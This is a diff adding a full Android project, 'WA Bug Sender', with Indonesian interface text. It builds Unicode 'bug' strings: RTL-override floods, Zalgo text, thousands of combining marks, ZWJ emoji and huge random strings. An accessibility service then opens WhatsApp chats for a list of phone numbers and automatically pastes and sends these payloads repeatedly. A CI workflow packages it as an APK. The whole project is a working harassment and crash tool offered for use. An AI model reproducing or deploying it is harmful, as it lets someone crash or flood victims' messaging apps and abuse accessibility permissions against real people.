@@ -1,0 +1,560 @@
+settings.gradle
+build.gradle
+app/build.gradle
+gradle/wrapper/gradle-wrapper.properties
+app/src/main/AndroidManifest.xml
+app/src/main/java/com/example/bugwa/MainActivity.java
+app/src/main/java/com/example/bugwa/Payload.java
+app/src/main/java/com/example/bugwa/AutoSenderService.java
+app/src/main/res/layout/activity_main.xml
+app/src/main/res/values/strings.xml
+app/src/main/res/xml/accessibility.xml
+.github/workflows/build.yml
+pluginManagement { repositories { google(); mavenCentral(); gradlePluginPortal() } }
+dependencyResolutionManagement { repositories { google(); mavenCentral() } }
+rootProject.name = "WABugSender"
+include ':app'
+plugins { id 'com.android.application' version '8.5.2' apply false }
+plugins { id 'com.android.application' }
+
+android {
+    namespace 'com.example.bugwa'
+    compileSdk 34
+    defaultConfig {
+        applicationId 'com.bugwa.sender'
+        minSdk 26
+        targetSdk 34
+        versionCode 1
+        versionName "1.0"
+    }
+    buildTypes { release { minifyEnabled false; signingConfig signingConfigs.debug } }
+    compileOptions {
+        sourceCompatibility JavaVersion.VERSION_17
+        targetCompatibility JavaVersion.VERSION_17
+    }
+}
+distributionBase=GRADLE_USER_HOME
+distributionPath=wrapper/dists
+distributionUrl=https\://services.gradle.org/distributions/gradle-8.7-bin.zip
+zipStoreBase=GRADLE_USER_HOME
+zipStorePath=wrapper/dists
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+    <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW"/>
+    <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES"/>
+
+    <application
+        android:label="@string/app_name"
+        android:icon="@android:drawable/sym_def_app_icon"
+        android:allowBackup="false">
+
+        <activity android:name=".MainActivity" android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN"/>
+                <category android:name="android.intent.category.LAUNCHER"/>
+            </intent-filter>
+        </activity>
+
+        <service
+            android:name=".AutoSenderService"
+            android:exported="true"
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+            <intent-filter>
+                <action android:name="android.accessibilityservice.AccessibilityService"/>
+            </intent-filter>
+            <meta-data
+                android:name="android.accessibilityservice"
+                android:resource="@xml/accessibility"/>
+        </service>
+
+    </application>
+</manifest>
+<?xml version="1.0" encoding="utf-8"?>
+<accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+    android:accessibilityEventTypes="typeWindowStateChanged|typeWindowContentChanged"
+    android:accessibilityFeedbackType="feedbackGeneric"
+    android:accessibilityFlags="flagReportViewIds|flagRetrieveInteractiveWindows"
+    android:canRetrieveWindowContent="true"
+    android:notificationTimeout="100"
+    android:description="@string/acc_desc"/>
+    <?xml version="1.0" encoding="utf-8"?>
+<resources>
+    <string name="app_name">WA Bug Sender</string>
+    <string name="acc_desc">Menekan tombol kirim WhatsApp secara otomatis.</string>
+</resources>
+package com.example.bugwa;
+
+import java.util.Random;
+
+public class Payload {
+
+    public static final String[] NAMES = {
+            "RTL Bomb", "Zalgo", "Emoji ZWJ", "Combining Marks",
+            "Ligature Bomb", "Arabic Mark", "Long Random", "Mixed"
+    };
+
+    private static final String[] MARKS = {
+            "\u0300", "\u0301", "\u0302", "\u0308", "\u0316",
+            "\u0317", "\u0330", "\u035C", "\u0360", "\u0361"
+    };
+
+    private static final String FAMILY =
+            "\uD83D\uDC68\u200D\uD83D\uDC69\u200D\uD83D\uDC67\u200D\uD83D\uDC66";
+
+    public static String make(int idx) {
+        switch (idx) {
+            case 0: return rep("\u202B\u202E\u200F\u200E", 800);
+            case 1: return zalgo(120, 45);
+            case 2: return rep(FAMILY, 900);
+            case 3: return "a" + rep("\u0315", 6000) + "b";
+            case 4: return rep("\uFDFD", 2000);
+            case 5: return rep("\u061C\u200F\u200E", 900);
+            case 6: return random(30000);
+            case 7: return rep("\u202B\u202E\u200F", 200) + rep(FAMILY, 300)
+                    + "a" + rep("\u0315", 3000);
+            default: return "test";
+        }
+    }
+
+    private static String rep(String s, int n) {
+        StringBuilder sb = new StringBuilder(s.length() * n);
+        for (int i = 0; i < n; i++) sb.append(s);
+        return sb.toString();
+    }
+
+    private static String zalgo(int base, int per) {
+        StringBuilder sb = new StringBuilder();
+        Random r = new Random();
+        for (int i = 0; i < base; i++) {
+            sb.append((char) ('a' + r.nextInt(26)));
+            for (int j = 0; j < per; j++) sb.append(MARKS[r.nextInt(MARKS.length)]);
+        }
+        return sb.toString();
+    }
+
+    private static String random(int n) {
+        String pool = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789"
+                + "\u00E0\u00E9\u00F1\u00FC\u03B1\u03B2\u0436\u05D0\u0627";
+        StringBuilder sb = new StringBuilder(n);
+        Random r = new Random();
+        for (int i = 0; i < n; i++) sb.append(pool.charAt(r.nextInt(pool.length())));
+        return sb.toString();
+    }
+}
+package com.example.bugwa;
+
+import android.accessibilityservice.AccessibilityService;
+import android.content.Context;
+import android.content.Intent;
+import android.content.pm.PackageManager;
+import android.net.Uri;
+import android.os.Handler;
+import android.os.Looper;
+import android.view.accessibility.AccessibilityEvent;
+import android.view.accessibility.AccessibilityNodeInfo;
+
+import java.util.ArrayDeque;
+import java.util.List;
+
+public class AutoSenderService extends AccessibilityService {
+
+    public interface Listener { void onStatus(String s); }
+
+    public static volatile Listener listener;
+    private static AutoSenderService instance;
+
+    private final Handler h = new Handler(Looper.getMainLooper());
+    private final ArrayDeque<String> queue = new ArrayDeque<>();
+
+    private String payload;
+    private int rep, repeatLeft, delay;
+    private int state = 0;   // 0 = idle, 1 = isi pesan, 2 = tekan kirim
+    private String current;
+
+    @Override public void onServiceConnected() { instance = this; }
+    @Override public void onDestroy() { instance = null; }
+    @Override public void onAccessibilityEvent(AccessibilityEvent e) {}
+    @Override public void onInterrupt() {}
+
+    public static void begin(Context c, List<String> nums, String p, int repetitions, int delayMs) {
+        c.startService(new Intent(c, AutoSenderService.class));
+        tryBegin(nums, p, repetitions, delayMs, 5);
+    }
+
+    private static void tryBegin(List<String> nums, String p, int repetitions, int delayMs, int tries) {
+        AutoSenderService s = instance;
+        if (s == null) {
+            if (tries > 0)
+                new Handler(Looper.getMainLooper())
+                        .postDelayed(() -> tryBegin(nums, p, repetitions, delayMs, tries - 1), 400);
+            else
+                notify("Service Accessibility belum siap.");
+            return;
+        }
+        s.h.removeCallbacksAndMessages(null);
+        s.queue.clear();
+        s.queue.addAll(nums);
+        s.payload = p;
+        s.rep = Math.max(1, repetitions);
+        s.delay = Math.max(800, delayMs);
+        s.state = 0;
+        s.nextNumber();
+    }
+
+    public static void stopAll() {
+        AutoSenderService s = instance;
+        if (s == null) return;
+        s.h.removeCallbacksAndMessages(null);
+        s.queue.clear();
+        s.state = 0;
+    }
+
+    private static void notify(String m) {
+        Listener l = listener;
+        if (l != null) l.onStatus(m);
+    }
+
+    private void nextNumber() {
+        if (queue.isEmpty()) {
+            state = 0;
+            notify("Selesai.");
+            return;
+        }
+        current = queue.poll();
+        repeatLeft = rep;
+        notify("Kirim ke " + current + " (" + queue.size() + " sisa)");
+        open(current);
+        state = 1;
+        h.postDelayed(this::tick, 1600);
+    }
+
+    private void open(String number) {
+        String pkg = waPackage();
+        Intent i = new Intent(Intent.ACTION_VIEW, Uri.parse("https://wa.me/" + number));
+        if (pkg != null) i.setPackage(pkg);
+        i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+        try { startActivity(i); } catch (Exception e) { notify("Gagal buka WA"); }
+    }
+
+    private String waPackage() {
+        PackageManager pm = getPackageManager();
+        for (String p : new String[]{"com.whatsapp", "com.whatsapp.w4b"}) {
+            try { pm.getPackageInfo(p, 0); return p; } catch (Exception ignored) {}
+        }
+        return null;
+    }
+
+    private void tick() {
+        if (state == 0) return;
+
+        AccessibilityNodeInfo root = getRootInActiveWindow();
+        if (root == null) { h.postDelayed(this::tick, 500); return; }
+
+        if (state == 1) {
+            AccessibilityNodeInfo entry = find(root, "entry");
+            if (entry == null) { h.postDelayed(this::tick, 500); return; }
+            entry.performAction(AccessibilityNodeInfo.ACTION_FOCUS);
+            entry.performAction(AccessibilityNodeInfo.ACTION_PASTE);
+            state = 2;
+            h.postDelayed(this::tick, 800);
+            return;
+        }
+
+        AccessibilityNodeInfo send = find(root, "send");
+        if (send == null) { h.postDelayed(this::tick, 500); return; }
+        send.performAction(AccessibilityNodeInfo.ACTION_CLICK);
+
+        repeatLeft--;
+        if (repeatLeft > 0) {
+            state = 1;
+            h.postDelayed(this::tick, delay);
+        } else {
+            state = 0;
+            h.postDelayed(() -> {
+                performGlobalAction(GLOBAL_ACTION_BACK);
+                nextNumber();
+            }, delay);
+        }
+    }
+
+    private AccessibilityNodeInfo find(AccessibilityNodeInfo root, String idSuffix) {
+        ArrayDeque<AccessibilityNodeInfo> q = new ArrayDeque<>();
+        q.add(root);
+        int guard = 0;
+        while (!q.isEmpty() && guard++ < 600) {
+            AccessibilityNodeInfo n = q.poll();
+            String v = n.getViewIdResourceName();
+            if (v != null && v.endsWith(":id/" + idSuffix)) return n;
+            for (int i = 0; i < n.getChildCount(); i++) {
+                AccessibilityNodeInfo c = n.getChild(i);
+                if (c != null) q.add(c);
+            }
+        }
+        return null;
+    }
+}
+package com.example.bugwa;
+
+import android.app.Activity;
+import android.content.ClipData;
+import android.content.ClipboardManager;
+import android.content.Context;
+import android.content.Intent;
+import android.net.Uri;
+import android.os.Bundle;
+import android.provider.Settings;
+import android.widget.ArrayAdapter;
+import android.widget.CheckBox;
+import android.widget.EditText;
+import android.widget.Spinner;
+import android.widget.TextView;
+import android.widget.Toast;
+
+import java.util.ArrayList;
+import java.util.LinkedHashSet;
+import java.util.List;
+import java.util.Set;
+
+public class MainActivity extends Activity {
+
+    private EditText eNumbers, eRepeat, eDelay;
+    private Spinner spType;
+    private TextView tvStatus;
+
+    @Override protected void onCreate(Bundle b) {
+        super.onCreate(b);
+        setContentView(R.layout.activity_main);
+
+        eNumbers = findViewById(R.id.numbers);
+        eRepeat  = findViewById(R.id.repeat);
+        eDelay   = findViewById(R.id.delay);
+        spType   = findViewById(R.id.type);
+        tvStatus = findViewById(R.id.status);
+
+        spType.setAdapter(new ArrayAdapter<>(this,
+                android.R.layout.simple_spinner_dropdown_item, Payload.NAMES));
+
+        findViewById(R.id.btnAcc).setOnClickListener(v ->
+                startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)));
+        findViewById(R.id.btnOverlay).setOnClickListener(v -> askOverlay());
+        findViewById(R.id.btnStart).setOnClickListener(v -> start());
+        findViewById(R.id.btnStop).setOnClickListener(v -> {
+            AutoSenderService.stopAll();
+            status("Dihentikan.");
+        });
+        findViewById(R.id.btnManual).setOnClickListener(v -> manual());
+
+        AutoSenderService.listener = this::status;
+        if (!Settings.canDrawOverlays(this)) askOverlay();
+    }
+
+    @Override protected void onDestroy() {
+        AutoSenderService.listener = null;
+        super.onDestroy();
+    }
+
+    private void askOverlay() {
+        Intent i = new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
+                Uri.parse("package:" + getPackageName()));
+        startActivity(i);
+    }
+
+    private boolean accEnabled() {
+        String flat = Settings.Secure.getString(getContentResolver(),
+                Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
+        return flat != null && flat.contains(getPackageName() + "/.AutoSenderService");
+    }
+
+    private int intOf(EditText e, int def) {
+        try { return Integer.parseInt(e.getText().toString().trim()); }
+        catch (Exception x) { return def; }
+    }
+
+    private List<String> parseNumbers() {
+        Set<String> set = new LinkedHashSet<>();
+        for (String raw : eNumbers.getText().toString().split("[\\s,;]+")) {
+            String n = raw.replaceAll("[^0-9]", "");
+            if (n.length() >= 7) set.add(n);
+        }
+        return new ArrayList<>(set);
+    }
+
+    private void start() {
+        List<String> nums = parseNumbers();
+        if (nums.isEmpty()) { status("Nomor kosong / tidak valid."); return; }
+        if (!accEnabled()) {
+            status("Aktifkan Accessibility dulu untuk mode otomatis.");
+            startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS));
+            return;
+        }
+        if (!Settings.canDrawOverlays(this)) {
+            status("Izinkan 'Display over other apps' dulu.");
+            askOverlay();
+            return;
+        }
+
+        String payload = Payload.make(spType.getSelectedItemPosition());
+        ClipboardManager cm = (ClipboardManager) getSystemService(Context.CLIPBOARD_SERVICE);
+        cm.setPrimaryClip(ClipData.newPlainText("payload", payload));
+
+        AutoSenderService.begin(this, nums, payload, intOf(eRepeat, 1), intOf(eDelay, 2500));
+        status("Mulai — " + nums.size() + " nomor, " + payload.length() + " karakter.");
+    }
+
+    private void manual() {
+        List<String> nums = parseNumbers();
+        String payload = Payload.make(spType.getSelectedItemPosition());
+        ClipboardManager cm = (ClipboardManager) getSystemService(Context.CLIPBOARD_SERVICE);
+        cm.setPrimaryClip(ClipData.newPlainText("payload", payload));
+
+        if (nums.isEmpty()) {
+            Toast.makeText(this, "Payload disalin ke clipboard.", Toast.LENGTH_SHORT).show();
+            return;
+        }
+        Intent i = new Intent(Intent.ACTION_VIEW, Uri.parse("https://wa.me/" + nums.get(0)));
+        i.setPackage("com.whatsapp");
+        i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+        try { startActivity(i); } catch (Exception e) { startActivity(i); }
+        status("Payload disalin. Tempel (paste) manual di chat.");
+    }
+
+    private void status(String s) {
+        runOnUiThread(() -> tvStatus.setText(s));
+    }
+}
+<?xml version="1.0" encoding="utf-8"?>
+<ScrollView xmlns:android="http://schemas.android.com/apk/res/android"
+    android:layout_width="match_parent"
+    android:layout_height="match_parent"
+    android:padding="16dp">
+
+    <LinearLayout
+        android:layout_width="match_parent"
+        android:layout_height="wrap_content"
+        android:orientation="vertical">
+
+        <TextView
+            android:layout_width="match_parent"
+            android:layout_height="wrap_content"
+            android:text="Nomor tujuan (satu per baris, format 628xxx)"/>
+
+        <EditText
+            android:id="@+id/numbers"
+            android:layout_width="match_parent"
+            android:layout_height="wrap_content"
+            android:minLines="4"
+            android:gravity="top"
+            android:inputType="textMultiLine|textNoSuggestions"
+            android:hint="628123456789"/>
+
+        <TextView
+            android:layout_width="match_parent"
+            android:layout_height="wrap_content"
+            android:layout_marginTop="12dp"
+            android:text="Jenis payload"/>
+
+        <Spinner
+            android:id="@+id/type"
+            android:layout_width="match_parent"
+            android:layout_height="wrap_content"/>
+
+        <LinearLayout
+            android:layout_width="match_parent"
+            android:layout_height="wrap_content"
+            android:layout_marginTop="12dp"
+            android:orientation="horizontal">
+
+            <LinearLayout
+                android:layout_width="0dp"
+                android:layout_height="wrap_content"
+                android:layout_weight="1"
+                android:orientation="vertical">
+                <TextView
+                    android:layout_width="match_parent"
+                    android:layout_height="wrap_content"
+                    android:text="Ulangan"/>
+                <EditText
+                    android:id="@+id/repeat"
+                    android:layout_width="match_parent"
+                    android:layout_height="wrap_content"
+                    android:inputType="number"
+                    android:text="1"/>
+            </LinearLayout>
+
+            <LinearLayout
+                android:layout_width="0dp"
+                android:layout_height="wrap_content"
+                android:layout_weight="1"
+                android:orientation="vertical">
+                <TextView
+                    android:layout_width="match_parent"
+                    android:layout_height="wrap_content"
+                    android:text="Jeda (ms)"/>
+                <EditText
+                    android:id="@+id/delay"
+                    android:layout_width="match_parent"
+                    android:layout_height="wrap_content"
+                    android:inputType="number"
+                    android:text="2500"/>
+            </LinearLayout>
+        </LinearLayout>
+
+        <Button
+            android:id="@+id/btnAcc"
+            android:layout_width="match_parent"
+            android:layout_height="wrap_content"
+            android:layout_marginTop="16dp"
+            android:text="1. Aktifkan Accessibility"/>
+
+        <Button
+            android:id="@+id/btnOverlay"
+            android:layout_width="match_parent"
+            android:layout_height="wrap_content"
+            android:text="2. Izinkan Display over other apps"/>
+
+        <Button
+            android:id="@+id/btnStart"
+            android:layout_width="match_parent"
+            android:layout_height="wrap_content"
+            android:layout_marginTop="8dp"
+            android:text="MULAI KIRIM OTOMATIS"/>
+
+        <Button
+            android:id="@+id/btnStop"
+            android:layout_width="match_parent"
+            android:layout_height="wrap_content"
+            android:text="STOP"/>
+
+        <Button
+            android:id="@+id/btnManual"
+            android:layout_width="match_parent"
+            android:layout_height="wrap_content"
+            android:text="Mode manual (payload ke clipboard)"/>
+
+        <TextView
+            android:id="@+id/status"
+            android:layout_width="match_parent"
+            android:layout_height="wrap_content"
+            android:layout_marginTop="12dp"
+            android:text="Siap."/>
+    </LinearLayout>
+</ScrollView>
+name: build
+on: [push, workflow_dispatch]
+jobs:
+  apk:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-java@v4
+        with:
+          distribution: temurin
+          java-version: '17'
+      - uses: gradle/actions/setup-gradle@v3
+      - run: gradle wrapper --gradle-version 8.7
+      - run: ./gradlew assembleDebug
+      - uses: actions/upload-artifact@v4
+        with:
+          name: apk
+          path: app/build/outputs/apk/debug/*.apk
